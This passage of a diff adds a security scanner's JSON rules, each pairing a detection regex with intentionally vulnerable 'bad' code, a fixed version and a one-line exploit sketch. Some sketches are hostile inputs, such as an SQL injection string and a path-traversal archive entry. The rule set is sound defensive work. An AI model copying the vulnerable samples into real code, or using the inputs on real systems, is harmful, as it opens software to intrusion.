+  "fix": "Remove it. For a certificate of your own, set NODE_EXTRA_CA_CERTS to its file.",
+  "exploit": "Anyone on the network path can answer in place of the real server, and read or change what is sent.",
+  "bad": "process.env.NODE_TLS_REJECT_UNAUTHORIZED = '0';",
+  "good": "https.get(url, { ca: fs.readFileSync('ca.pem') });",
+  "more": []
+ },
+ {
+  "id": "JS022",
+  "title": "Mass assignment",
+  "severity": "medium",
+  "cwe": 915,
+  "langs": [
+   "javascript"
+  ],
+  "pattern": {
+   "source": "\\.(?:create|insertOne|updateOne|update|findByIdAndUpdate|findOneAndUpdate|build)\\s*\\((?:[^()]*,)?\\s*(?:\\{\\s*(?:\\$set\\s*:|\\.\\.\\.)\\s*)?req\\.body\\s*[,)}]",
+   "flags": ""
+  },
+  "why": "all fields of the request are saved, also ones the form does not have, such as role.",
+  "fix": "Pick the fields: const { name, email } = req.body.",
+  "exploit": "Adding \"role\":\"admin\" to the request of the sign-up form makes an administrator.",
+  "bad": "await User.create(req.body);",
+  "good": "const { name, email } = req.body;\nawait User.create({ name, email });",
+  "more": [
+   {
+    "bad": "await User.findByIdAndUpdate(id, { $set: req.body });",
+    "good": "await User.findByIdAndUpdate(id, { $set: { name: String(req.body.name) } });"
+   }
+  ]
+ },
+ {
+  "id": "PY009",
+  "title": "Archive can write anywhere",
+  "severity": "medium",
+  "cwe": 22,
+  "langs": [
+   "python"
+  ],
+  "methods": "extractall",
+  "why": "names inside a tar file can have \"../\" in them, and so leave the folder it is unpacked to.",
+  "fix": "Pass filter='data' (Python 3.12, and later versions of 3.8 to 3.11).",
+  "exploit": "An archive with an entry called ../../home/user/.bashrc overwrites that file when it is unpacked.",
+  "bad": "import tarfile\ntarfile.open(name).extractall(folder)",
+  "good": "import tarfile\ntarfile.open(name).extractall(folder, filter='data')",
+  "more": [],
+  "when": {
+   "file": {
+    "source": "\\btarfile\\b",
+    "flags": ""
+   },
+   "lacks": [
+    {
+     "where": -1,
+     "source": "\\bfilter\\s*=",
+     "flags": ""
+    }
+   ]
+  }
+ },
+ {
+  "id": "PY010",
+  "title": "XML parser open to attacks",
+  "severity": "medium",
+  "cwe": 611,
+  "langs": [
+   "python"
+  ],
+  "pattern": {
+   "source": "(?<![\\w.])(?:xml\\.etree\\.ElementTree|ElementTree|ET|xml\\.dom\\.minidom|minidom|xml\\.sax|lxml\\.etree|etree)\\.(?:parse|fromstring|parseString|XML)\\s*\\(",
+   "flags": ""
+  },
+  "why": "a small document can expand to gigabytes, and lxml may also read files that it names.",
+  "fix": "Use the same function from the defusedxml package for XML that comes from others.",
+  "exploit": "The \"billion laughs\" document nests entities ten times ten, until the server has no memory left.",
+  "bad": "import xml.etree.ElementTree as ET\nroot = ET.fromstring(data)",
+  "good": "import defusedxml.ElementTree as ET\nroot = ET.fromstring(data)",
+  "more": [
+   {
+    "bad": "from lxml import etree\ntree = etree.parse(upload)",
+    "good": "from defusedxml.lxml import parse\ntree = parse(upload)"
+   }
+  ],
+  "when": {
+   "without": {
+    "source": "\\bdefusedxml\\b",
+    "flags": ""
+   }
+  }
+ },
+ {
+  "id": "PY011",
+  "title": "JWT read without checking it",
+  "severity": "high",
+  "cwe": 347,
+  "langs": [
+   "python"
+  ],
+  "pattern": {
+   "source": "[\"']verify_signature[\"']\\s*:\\s*False|\\balgorithms\\s*=\\s*\\[[^\\]]*[\"']none[\"']",
+   "flags": "i"
+  },
+  "view": "text",
+  "why": "nothing proves that the token was made by you, so anyone can write their own.",
+  "fix": "Use jwt.decode(token, key, algorithms=['RS256']).",
+  "exploit": "The attacker changes the user ID or role in the token and sends it with any signature, or none.",
+  "bad": "user = jwt.decode(token, options={'verify_signature': False})",
+  "good": "user = jwt.decode(token, key, algorithms=['RS256'])",
+  "more": []
+ },
+ {
+  "id": "PY012",
+  "title": "Development server open to the network",
+  "severity": "low",
+  "cwe": 668,
+  "langs": [
+   "python"
+  ],
+  "pattern": {
+   "source": "\\.run\\s*\\([^()]*\\bhost\\s*=\\s*[\"']0\\.0\\.0\\.0[\"']",
+   "flags": ""
+  },
+  "view": "text",
+  "why": "the server built into Flask is meant for your own computer only.",
+  "fix": "Leave out host, or run it behind gunicorn or waitress.",
+  "exploit": "Everyone in the same network can reach it, and with debug mode on also run code.",
+  "bad": "app.run(host='0.0.0.0')",
+  "good": "app.run(host='127.0.0.1')",
+  "more": []
+ },
+ {
+  "id": "PY013",
+  "title": "Permission checked with assert",
+  "severity": "medium",
+  "cwe": 617,
+  "langs": [
+   "python"
+  ],
+  "pattern": {
+   "source": "\\bassert\\s+[^\\n]*\\b(?:is_admin|is_authenticated|is_staff|is_superuser|has_perm\\w*|authorized|logged_in)\\b",
+   "flags": "i"
+  },
+  "why": "python -O leaves out every assert, and the check with it.",
+  "fix": "Use if and raise PermissionError.",
+  "exploit": "In production with optimisation on, the check is simply gone, and everyone gets in.",
+  "bad": "assert user.is_admin\ndelete(item)",
+  "good": "if not user.is_admin:\n    raise PermissionError\ndelete(item)",
+  "more": []
+ },
+ {
+  "id": "PY014",
+  "title": "CSRF protection turned off",
+  "severity": "medium",
+  "cwe": 352,
+  "langs": [
+   "python"
+  ],
+  "pattern": {
+   "source": "@(?:\\w+\\.)?csrf_exempt\\b|@csrf\\.exempt\\b",
+   "flags": ""
+  },
+  "why": "other websites can send this request in the name of a visitor who is signed in.",
+  "fix": "Remove it, and send the CSRF token with the form or in a header.",
+  "exploit": "A page of the attacker submits a hidden form to your site, and the browser adds the cookies of the victim.",
+  "bad": "@csrf_exempt\ndef pay(request):\n    return send(request)",
+  "good": "def pay(request):\n    return send(request)",
+  "more": []
+ },
+ {
+  "id": "PY015",
+  "title": "Unknown SSH servers are trusted",
+  "severity": "medium",
+  "cwe": 295,
+  "langs": [
+   "python"
+  ],
+  "pattern": {
+   "source": "\\b(?:AutoAddPolicy|WarningPolicy)\\b",
+   "flags": ""
+  },
+  "why": "the first connection accepts whoever answers, so a fake server is not noticed.",
+  "fix": "Load the known hosts, and use RejectPolicy.",
+  "exploit": "Someone on the network path answers in place of the server, and gets the password and all commands.",
+  "bad": "client.set_missing_host_key_policy(paramiko.AutoAddPolicy())",
+  "good": "client.load_system_host_keys()\nclient.set_missing_host_key_policy(paramiko.RejectPolicy())",
+  "more": []
+ },
+ {
+  "id": "PY016",
+  "title": "Cross-site scripting (marked as safe)",
+  "severity": "medium",
+  "cwe": 79,
+  "langs": [
+   "python"
+  ],
+  "calls": "mark_safe|(?:markupsafe\\.)?Markup",
+  "why": "the template no longer escapes the text, so scripts in it run.",
+  "fix": "Use format_html('<b>{}</b>', name), which escapes the values.",
+  "exploit": "A name such as <script>...</script> runs in the browser of everyone who sees the page.",
+  "bad": "mark_safe('<b>' + name + '</b>')",
+  "good": "format_html('<b>{}</b>', name)",
+  "more": [
+   {
+    "bad": "Markup(request.args['bio'])",
+    "good": "Markup(escape(request.args['bio']))"
+   }
+  ],
+  "when": {
+   "arg": [
+    0
+   ],
+   "safe": "(?:\\w+\\.)?(?:conditional_)?escape",
+   "hot": "high",
+   "warm": "medium"
+  }
+ },
+ {
+  "id": "PY017",
+  "title": "Jinja2 without escaping",
+  "severity": "medium",
+  "cwe": 79,
+  "langs": [
+   "python"
+  ],
+  "pattern": {
+   "source": "\\bEnvironment\\s*\\((?:(?!\\bautoescape\\s*=\\s*(?!False))[^()]|\\([^()]*\\))*\\)",
+   "flags": ""
+  },
+  "why": "outside of Flask, Jinja2 does not escape values by itself.",
+  "fix": "Pass autoescape=select_autoescape().",
+  "exploit": "Every value on the page that a user can set becomes a place to inject a script.",
+  "bad": "from jinja2 import Environment\nenv = Environment(loader=loader)",
+  "good": "from jinja2 import Environment, select_autoescape\nenv = Environment(loader=loader, autoescape=select_autoescape())",
+  "more": [],
+  "when": {
+   "file": {
+    "source": "\\bjinja2\\b",
+    "flags": ""
+   }
+  }
+ },
+ {
+  "id": "PY018",
+  "title": "Open redirect",
+  "severity": "medium",
+  "cwe": 601,
+  "langs": [
+   "python"
+  ],
+  "calls": "(?:flask\\.)?redirect|HttpResponseRedirect",
+  "why": "user input decides where the browser is sent, which helps phishing.",
+  "fix": "Redirect to paths of your own, or check with url_has_allowed_host_and_scheme().",
+  "exploit": "A link to your site leads on to a copy of your sign-in page, which the victim trusts.",
+  "bad": "redirect(request.args['next'])",
+  "good": "redirect(url_for('home'))",
+  "more": [],
+  "when": {
+   "arg": [
+    0
+   ],
+   "safe": "(?:flask\\.)?url_for",
+   "hot": "medium"
+  }
+ },
+ {
+  "id": "PY019",
+  "title": "File that everyone can change",
+  "severity": "medium",
+  "cwe": 732,
+  "langs": [
+   "python"
+  ],
+  "pattern": {
+   "source": "\\bos\\.chmod\\s*\\([^()]*,\\s*0o?777\\s*\\)",
+   "flags": ""
+  },
+  "why": "every user of the computer can change the file.",
+  "fix": "Give only the rights that are needed, such as 0o600.",
+  "exploit": "Another account on the server changes a script that yours runs later.",
+  "bad": "os.chmod('run.sh', 0o777)",
+  "good": "os.chmod('run.sh', 0o700)",
+  "more": []
+ },
+ {
+  "id": "PY020",
+  "title": "Model or data file that can run code",
+  "severity": "medium",
+  "cwe": 502,
+  "langs": [
+   "python"
+  ],
+  "calls": "torch\\.load|joblib\\.load|dill\\.loads?|cloudpickle\\.loads?|(?:pandas|pd)\\.read_pickle|shelve\\.open",
+  "why": "these formats are pickle inside, and loading one from others can execute code.",
+  "fix": "Use torch.load(f, weights_only=True), safetensors, or a format such as Parquet or JSON.",
+  "exploit": "A model from a public site is prepared so that loading it starts a program of the attacker.",
+  "bad": "model = torch.load('model.pt')",
+  "good": "model = torch.load('model.pt', weights_only=True)",
+  "more": [
+   {
+    "bad": "import joblib\nmodel = joblib.load(path)",
+    "good": "import json\nmodel = json.load(open('model.json'))"
+   }
+  ],
+  "when": {
+   "lacks": [
+    {
+     "where": -1,
+     "source": "\\bweights_only\\s*=\\s*True\\b",
+     "flags": ""
+    }
+   ]
+  }
+ },
+ {
+  "id": "C011",
+  "title": "File checked before it is opened",
+  "severity": "medium",
+  "cwe": 367,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\baccess\\s*\\(\\s*([^,()]+?)\\s*,[^;{}]*\\)[^;{}]*[;{][^{}]{0,300}?\\b(?:f?open|remove|unlink)\\s*\\(\\s*\\1\\b",
+   "flags": ""
+  },
+  "why": "the file can be exchanged between the check and the use.",
+  "fix": "Open it right away and handle the error. Check the open file with fstat().",
+  "exploit": "In that moment, another program replaces the file with a link to one that only yours may read or write.",
+  "bad": "void f(const char *p) {\n  if (access(p, W_OK) == 0) {\n    FILE *h = fopen(p, \"w\");\n  }\n}",
+  "good": "void f(const char *p) {\n  FILE *h = fopen(p, \"w\");\n  if (!h) return;\n}",
+  "more": []
+ },
+ {
+  "id": "C012",
+  "title": "File that everyone can change",
+  "severity": "medium",
+  "cwe": 732,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bf?chmod\\s*\\([^;]*,\\s*0?0?777\\s*\\)|\\bumask\\s*\\(\\s*0+\\s*\\)",
+   "flags": ""
+  },
+  "why": "every user of the computer can change the file.",
+  "fix": "Give only the rights that are needed, such as 0600.",
+  "exploit": "Another account on the server changes a file that your program trusts.",
+  "bad": "void f(void) { chmod(\"/etc/app.conf\", 0777); }",
+  "good": "void f(void) { chmod(\"/etc/app.conf\", 0600); }",
+  "more": [
+   {
+    "bad": "void f(void) { umask(0); }",
+    "good": "void f(void) { umask(077); }"
+   }
+  ]
+ },
+ {
+  "id": "C013",
+  "title": "Predictable random value",
+  "severity": "high",
+  "cwe": 338,
+  "langs": [
+   "c"
+  ],
+  "calls": "(?:std::)?(?:rand|random|rand_r|lrand48)",
+  "why": "rand() can be predicted, so it must not make tokens, passwords or keys.",
+  "fix": "Use getrandom() or arc4random_buf(), BCryptGenRandom() on Windows, or RAND_bytes() from OpenSSL.",
+  "exploit": "Started with the time, rand() gives one of a few thousand rows of numbers. The attacker tries them all.",
+  "bad": "int f(void) { int token = rand(); return token; }",
+  "good": "int f(void) { int token; getrandom(&token, sizeof(token), 0); return token; }",
+  "more": [
+   {
+    "bad": "std::string f() { std::string password; password += 'a' + std::rand() % 26; return password; }",
+    "good": "std::string f() { unsigned char b[16]; RAND_bytes(b, 16); return hex(b); }"
+   }
+  ],
+  "when": {
+   "line": {
+    "source": "token|passw|secret|session|nonce|otp|csrf|salt|api_?key|reset",
+    "flags": "i"
+   }
+  }
+ },
+ {
+  "id": "C014",
+  "title": "Memory freed twice",
+  "severity": "high",
+  "cwe": 415,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bfree\\s*\\(\\s*(\\w+)\\s*\\)\\s*;(?:(?!\\b\\1\\b|\\breturn\\b)[^{}])*\\bfree\\s*\\(\\s*\\1\\s*\\)",
+   "flags": ""
+  },
+  "why": "the second free() damages the records of the heap.",
+  "fix": "Free it in one place, and set the pointer to NULL.",
+  "exploit": "Between the two, the attacker has the same memory handed out again. The second free() then frees their data.",
+  "bad": "void f(char *p) { free(p); log_it(); free(p); }",
+  "good": "void f(char *p) { free(p); p = NULL; log_it(); }",
+  "more": []
+ },
+ {
+  "id": "C015",
+  "title": "Local array is returned",
+  "severity": "high",
+  "cwe": 562,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "(?<!\\bstatic\\s+(?:const\\s+)?)\\b(?:char|int|unsigned|uint8_t|float|double)\\s+(\\w+)\\s*\\[[^\\]]*\\]\\s*(?:=[^;]*)?;[^{}]*\\breturn\\s+&?\\1\\s*;",
+   "flags": ""
+  },
+  "why": "the array is gone when the function ends, and the caller reads whatever comes there next.",
+  "fix": "Let the caller pass a buffer and its size, or return a std::string.",
+  "exploit": "Later calls write over that part of the stack, so the text can hold secrets or values an attacker chose.",
+  "bad": "char *name(void) {\n  char buf[32];\n  read_name(buf);\n  return buf;\n}",
+  "good": "void name(char *buf, size_t n) {\n  read_name(buf, n);\n}",
+  "more": [
+   {
+    "bad": "int *f() {\n  int found[4] = {0};\n  return found;\n}",
+    "good": "std::array<int, 4> f() {\n  return {0, 0, 0, 0};\n}"
+   }
+  ]
+ },
+ {
+  "id": "C016",
+  "title": "Loop goes one too far",
+  "severity": "medium",
+  "cwe": 193,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bfor\\s*\\([^;{}]*;\\s*\\w+\\s*<=\\s*(?:sizeof\\b|\\w+(?:\\.|->)(?:size|length)\\s*\\(\\s*\\))",
+   "flags": ""
+  },
+  "why": "the last round is behind the end, as counting starts at 0.",
+  "fix": "Use < in place of <=, or for (auto &x : list).",
+  "exploit": "One byte behind a buffer is often enough to change a length or the lowest byte of a pointer.",
+  "bad": "void f(std::vector<int> &v) {\n  for (size_t i = 0; i <= v.size(); i++) v[i] = 0;\n}",
+  "good": "void f(std::vector<int> &v) {\n  for (size_t i = 0; i < v.size(); i++) v[i] = 0;\n}",
+  "more": []
+ },
+ {
+  "id": "C017",
+  "title": "Weak hash or cipher",
+  "severity": "medium",
+  "cwe": 327,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\b(?:MD4|MD5|SHA1)(?:_Init)?\\s*\\(|\\bEVP_(?:md4|md5|sha1|rc4|rc2\\w*|des_\\w+|bf_ecb|aes_\\d+_ecb)\\s*\\(|\\bCALG_(?:MD5|SHA1|RC4|DES)\\b|\\bBCRYPT_(?:MD5|SHA1|RC4|DES)_ALGORITHM\\b",
+   "flags": ""
+  },
+  "why": "these are broken, and ECB shows patterns in the data.",
+  "fix": "Use EVP_sha256() to hash, and EVP_aes_256_gcm() to encrypt.",
+  "exploit": "Two files with the same MD5 or SHA-1 can be made on purpose, so a signed file can be exchanged.",
+  "bad": "void f(EVP_MD_CTX *c) { EVP_DigestInit_ex(c, EVP_md5(), NULL); }",
+  "good": "void f(EVP_MD_CTX *c) { EVP_DigestInit_ex(c, EVP_sha256(), NULL); }",
+  "more": [
+   {
+    "bad": "void f(HCRYPTPROV p, HCRYPTHASH *h) { CryptCreateHash(p, CALG_MD5, 0, 0, h); }",
+    "good": "void f(HCRYPTPROV p, HCRYPTHASH *h) { CryptCreateHash(p, CALG_SHA_256, 0, 0, h); }"
+   }
+  ]
+ },
+ {
+  "id": "C018",
+  "title": "TLS certificate check disabled",
+  "severity": "high",
+  "cwe": 295,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bSSL_VERIFY_NONE\\b|\\bCURLOPT_SSL_VERIFY(?:PEER|HOST)\\s*,\\s*(?:0L?|false|FALSE)\\b|\\bverify_none\\b",
+   "flags": ""
+  },
+  "why": "anyone on the network can impersonate the server and read or change the traffic.",
+  "fix": "Keep it on (SSL_VERIFY_PEER), and add the right CA certificate if one is missing.",
+  "exploit": "Someone in the same network answers in place of the server with a certificate of their own.",
+  "bad": "void f(CURL *c) { curl_easy_setopt(c, CURLOPT_SSL_VERIFYPEER, 0L); }",
+  "good": "void f(CURL *c) { curl_easy_setopt(c, CURLOPT_SSL_VERIFYPEER, 1L); }",
+  "more": [
+   {
+    "bad": "void f(SSL_CTX *c) { SSL_CTX_set_verify(c, SSL_VERIFY_NONE, NULL); }",
+    "good": "void f(SSL_CTX *c) { SSL_CTX_set_verify(c, SSL_VERIFY_PEER, NULL); }"
+   },
+   {
+    "bad": "void f(ssl::context &c) { c.set_verify_mode(ssl::verify_none); }",
+    "good": "void f(ssl::context &c) { c.set_verify_mode(ssl::verify_peer); }"
+   }
+  ]
+ },
+ {
+  "id": "C019",
+  "title": "SQL injection",
+  "severity": "high",
+  "cwe": 89,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\"\\s*(?:SELECT\\s[^\"\\n]*\\sFROM|INSERT\\s+INTO|UPDATE\\s[^\"\\n]*\\sSET|DELETE\\s+FROM)\\b[^\"\\n]*(?:%s|\"\\s*\\+\\s*\\w)",
+   "flags": "i"
+  },
+  "view": "text",
+  "why": "values are pasted into an SQL query, so they can change what it does.",
+  "fix": "Use sqlite3_prepare_v2() with ? and sqlite3_bind_text(), or the like for your database.",
+  "exploit": "A name such as ' OR 1=1 -- makes the query return every row.",
+  "bad": "void f(std::string name) {\n  std::string q = \"SELECT * FROM users WHERE name = '\" + name + \"'\";\n}",
+  "good": "void f(sqlite3 *db, sqlite3_stmt **s) {\n  sqlite3_prepare_v2(db, \"SELECT * FROM users WHERE name = ?\", -1, s, 0);\n}",
+  "more": [
+   {
+    "bad": "void f(char *id) {\n  char q[200];\n  snprintf(q, sizeof(q), \"DELETE FROM posts WHERE id = '%s'\", id);\n}",
+    "good": "void f(sqlite3_stmt *s, const char *id) {\n  sqlite3_bind_text(s, 1, id, -1, SQLITE_TRANSIENT);\n}"
+   }
+  ]
+ },
+ {
+  "id": "C020",
+  "title": "DLL loaded by its name only",
+  "severity": "medium",
+  "cwe": 427,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bLoadLibrary[AW]?\\s*\\(\\s*(?:TEXT\\s*\\(\\s*|_T\\s*\\(\\s*|L)?\"[^\"\\\\/:\\n]+\"",
+   "flags": ""
+  },
+  "view": "text",
+  "why": "Windows searches several folders for it, and some of them others can write to.",
+  "fix": "Use LoadLibraryExW(name, NULL, LOAD_LIBRARY_SEARCH_SYSTEM32), or a full path.",
+  "exploit": "A file with that name in the folder of the program, such as Downloads, is loaded and runs with its rights.",
+  "bad": "void f(void) { LoadLibraryW(L\"version.dll\"); }",
+  "good": "void f(void) { LoadLibraryExW(L\"version.dll\", NULL, LOAD_LIBRARY_SEARCH_SYSTEM32); }",
+  "more": []
+ },
+ {
+  "id": "C021",
+  "title": "Secret may stay in memory",
+  "severity": "low",
+  "cwe": 14,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\b(?:memset|ZeroMemory)\\s*\\(\\s*&?\\w*(?:passw|pwd|secret|token|priv_?key)\\w*\\s*,",
+   "flags": "i"
+  },
+  "why": "the compiler may leave out this call, as nothing reads the memory after it.",
+  "fix": "Use explicit_bzero(), memset_s() or, on Windows, SecureZeroMemory().",
+  "exploit": "The password is still there in a crash report, in the swap file, or for a bug that reads too far.",
+  "bad": "void f(char *password, size_t n) { memset(password, 0, n); }",
+  "good": "void f(char *password, size_t n) { explicit_bzero(password, n); }",
+  "more": []
+ },
+ {
+  "id": "CPP001",
+  "title": "new[] with delete",
+  "severity": "high",
+  "cwe": 762,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\b(\\w+)\\s*(?:=\\s*|\\(\\s*|\\{\\s*)new\\s+[\\w:<>, ]+?\\s*\\[[^\\]]*\\][^;]*;[^]{0,1500}?\\bdelete\\s+\\1\\s*;",
+   "flags": ""
+  },
+  "why": "only the first element is destroyed, and the heap can be damaged.",
+  "fix": "Use delete[], or better std::vector or std::unique_ptr<T[]>.",
+  "exploit": "The program frees memory at the wrong place, which can crash it or be turned into control over the heap.",
+  "bad": "void f() {\n  int *a = new int[10];\n  use(a);\n  delete a;\n}",
+  "good": "void f() {\n  std::vector<int> a(10);\n  use(a.data());\n}",
+  "more": [
+   {
+    "bad": "void f(int n) {\n  Item *list(new Item[n]);\n  delete list;\n}",
+    "good": "void f(int n) {\n  auto list = std::make_unique<Item[]>(n);\n}"
+   }
+  ]
+ },
+ {
+  "id": "CPP002",
+  "title": "new and free() mixed",
+  "severity": "high",
+  "cwe": 762,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\b(\\w+)\\s*=\\s*new\\b[^;]*;[^]{0,1500}?\\bfree\\s*\\(\\s*\\1\\s*\\)|\\b(\\w+)\\s*=\\s*(?:\\([^()]*\\)\\s*|(?:static|reinterpret)_cast<[^>]*>\\s*\\(\\s*)?(?:std::)?(?:malloc|calloc)\\s*\\([^;]*;[^]{0,1500}?\\bdelete\\s*(?:\\[\\s*\\]\\s*)?\\2\\b",
+   "flags": ""
+  },
+  "why": "the two keep their records in different ways, and no destructor runs.",
+  "fix": "Free memory the way it was made, or let std::unique_ptr do it.",
+  "exploit": "The records of the heap are damaged, which can crash the program or let an attacker write elsewhere.",
+  "bad": "void f() {\n  Item *p = new Item();\n  free(p);\n}",
+  "good": "void f() {\n  auto p = std::make_unique<Item>();\n}",
+  "more": [
+   {
+    "bad": "void f() {\n  char *b = (char *)malloc(10);\n  delete[] b;\n}",
+    "good": "void f() {\n  char *b = (char *)malloc(10);\n  free(b);\n}"
+   }
+  ]
+ },
+ {
+  "id": "CPP003",
+  "title": "Object used after delete",
+  "severity": "high",
+  "cwe": 416,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bdelete\\s*(?:\\[\\s*\\]\\s*)?(\\w+)\\s*;(?:(?!\\b\\1\\b|\\b(?:return|break|continue|case)\\b)[^{}#])*\\b\\1\\s*(?:->|\\[|\\.)",
+   "flags": ""
+  },
+  "why": "the memory may belong to something else by then.",
+  "fix": "Use it before, or keep it in a std::unique_ptr or std::shared_ptr.",
+  "exploit": "The attacker fills the freed memory with their own data, and with it the table of functions the object calls.",
+  "bad": "void f(Item *p) {\n  delete p;\n  p->close();\n}",
+  "good": "void f(Item *p) {\n  p->close();\n  delete p;\n}",
+  "more": [
+   {
+    "bad": "void f(int *a) {\n  delete[] a;\n  a[0] = 1;\n}",
+    "good": "void f(std::vector<int> &a) {\n  a[0] = 1;\n}"
+   }
+  ]
+ },
+ {
+  "id": "CPP004",
+  "title": "Object deleted twice",
+  "severity": "high",
+  "cwe": 415,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bdelete\\s*(?:\\[\\s*\\]\\s*)?(\\w+)\\s*;(?:(?!\\b\\1\\b|\\b(?:return|break|continue|case)\\b)[^{}#])*\\bdelete\\s*(?:\\[\\s*\\]\\s*)?\\1\\s*;",
+   "flags": ""
+  },
+  "why": "the destructor runs twice, and the heap is damaged.",
+  "fix": "Give the object one owner: std::unique_ptr deletes it exactly once.",
+  "exploit": "Between the two, the attacker has the same memory handed out again. The second delete then works on their data.",
+  "bad": "void f(Item *p) {\n  delete p;\n  report();\n  delete p;\n}",
+  "good": "void f(std::unique_ptr<Item> p) {\n  report();\n}",
+  "more": []
+ },
+ {
+  "id": "CPP005",
+  "title": "Pointer into a string that is gone",
+  "severity": "high",
+  "cwe": 416,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bchar\\s*\\*\\s*\\w+\\s*=\\s*(?:std::string\\s*\\([^;]*\\)|(?:std::)?to_string\\s*\\([^;]*\\)|\\w+\\.str\\s*\\(\\s*\\)|\\([^()]*\\+[^()]*\\))\\s*\\.\\s*(?:c_str|data)\\s*\\(\\s*\\)\\s*;",
+   "flags": ""
+  },
+  "why": "the string ends with this line, and the pointer then leads to freed memory.",
+  "fix": "Keep the string in a variable first: std::string s = a + b; const char *p = s.c_str();",
+  "exploit": "What is read there later can be other data of the program, or text an attacker placed there.",
+  "bad": "void f(std::string a, std::string b) {\n  const char *p = (a + b).c_str();\n  use(p);\n}",
+  "good": "void f(std::string a, std::string b) {\n  std::string s = a + b;\n  use(s.c_str());\n}",
+  "more": [
+   {
+    "bad": "void f(std::ostringstream &out) {\n  const char *p = out.str().c_str();\n}",
+    "good": "void f(std::ostringstream &out) {\n  const std::string s = out.str();\n  const char *p = s.c_str();\n}"
+   }
+  ]
+ },
+ {
+  "id": "CPP006",
+  "title": "View of a local string is returned",
+  "severity": "high",
+  "cwe": 562,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\b(?:(?:std::)?string_view\\s+|(?:const\\s+)?std::string\\s*&\\s*|(?:std::)?span<[^<>]*>\\s+)[\\w:]+\\s*\\([^(){}]*\\)\\s*(?:const\\s*)?\\{[^{}]*(?<!\\bstatic\\s+(?:const\\s+)?)\\bstd::(?:string|vector<[^<>]*>)\\s+(\\w+)\\b[^{}]*\\breturn\\s+\\1\\s*;",
+   "flags": ""
+  },
+  "why": "the string is destroyed when the function ends, and the view leads to freed memory.",
+  "fix": "Return std::string by value. It is moved, not copied.",
+  "exploit": "What the caller reads can be other data of the program, or text an attacker placed there.",
+  "bad": "std::string_view name(int id) {\n  std::string s = lookup(id);\n  return s;\n}",
+  "good": "std::string name(int id) {\n  std::string s = lookup(id);\n  return s;\n}",
+  "more": [
+   {
+    "bad": "const std::string &title() {\n  std::string t = \"none\";\n  return t;\n}",
+    "good": "const std::string &title() {\n  static const std::string t = \"none\";\n  return t;\n}"
+   }
+  ]
+ },
+ {
+  "id": "CPP007",
+  "title": "cin >> into a char array",
+  "severity": "high",
+  "cwe": 120,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bchar\\s+(\\w+)\\s*\\[[^\\]]*\\]\\s*(?:=[^;]*)?;(?:(?!\\bsetw\\b|\\.width\\b)[^{}])*\\bcin\\s*>>\\s*\\1\\b",
+   "flags": ""
+  },
+  "why": "before C++20 nothing limits the length, so a long word overflows the array.",
+  "fix": "Read into a std::string.",
+  "exploit": "A word longer than the array writes over what is next to it on the stack, up to the return address.",
+  "bad": "int main() {\n  char name[16];\n  std::cin >> name;\n}",
+  "good": "int main() {\n  std::string name;\n  std::cin >> name;\n}",
+  "more": []
+ },
+ {
+  "id": "CPP008",
+  "title": "Base class without a virtual destructor",
+  "severity": "medium",
+  "cwe": 1079,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\b(?:class|struct)\\s+(\\w+)\\s*\\{(?=[^{}]*\\bvirtual\\b)(?![^{}]*~\\s*\\1\\b)[^{}]*\\}",
+   "flags": ""
+  },
+  "why": "deleting an object through this class leaves out the destructor of the real one.",
+  "fix": "Add virtual ~Name() = default;",
+  "exploit": "What the derived class holds is never freed or erased, such as open files, locks and keys.",
+  "bad": "class Shape {\npublic:\n  virtual void draw();\n};",
+  "good": "class Shape {\npublic:\n  virtual ~Shape() = default;\n  virtual void draw();\n};",
+  "more": []
+ },
+ {
+  "id": "CPP009",
+  "title": "List changed while going through it",
+  "severity": "high",
+  "cwe": 416,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bfor\\s*\\(\\s*(?:const\\s+)?[\\w:<>]+\\s*[&*]{0,2}\\s*\\w+\\s*:\\s*(\\w+)\\s*\\)\\s*\\{(?![^{}]*\\b(?:break|return)\\b)[^{}]*\\b\\1\\s*\\.\\s*(?:push_back|emplace_back|erase|insert|clear|resize)\\s*\\(",
+   "flags": ""
+  },
+  "why": "the loop goes on with places in memory that are no longer valid.",
+  "fix": "Collect the changes and apply them after the loop, or use std::erase_if().",
+  "exploit": "If the list has to grow, its old memory is freed, and the loop reads and writes there.",
+  "bad": "void f(std::vector<int> &v) {\n  for (auto x : v) { v.push_back(x); }\n}",
+  "good": "void f(std::vector<int> &v) {\n  std::erase_if(v, [](int x) { return x < 0; });\n}",
+  "more": [
+   {
+    "bad": "void f(std::vector<int> &v) {\n  for (int &x : v) { if (x < 0) v.erase(v.begin()); }\n}",
+    "good": "void f(std::vector<int> &v) {\n  v.erase(std::remove(v.begin(), v.end(), 0), v.end());\n}"
+   }
+  ]
+ },
+ {
+  "id": "CPP010",
+  "title": "Exception silently ignored",
+  "severity": "low",
+  "cwe": 390,
+  "langs": [
+   "c"
+  ],
+  "pattern": {
+   "source": "\\bcatch\\s*\\([^()]*\\)\\s*\\{\\s*\\}",
+   "flags": ""
+  },
+  "why": "failures, including security ones, disappear without a trace.",
+  "fix": "Handle or log it, or add a comment saying why it is safe to ignore.",
+  "exploit": "An attacker makes a check fail on purpose, and the program goes on as if it had passed.",
+  "bad": "void f() { try { check(); } catch (...) {} }",
+  "good": "void f() { try { check(); } catch (const std::exception &e) { log(e.what()); } }",
+  "more": [],
+  "when": {
+   "explained": true
+  }
+ },
+ {
+  "id": "CPP011",
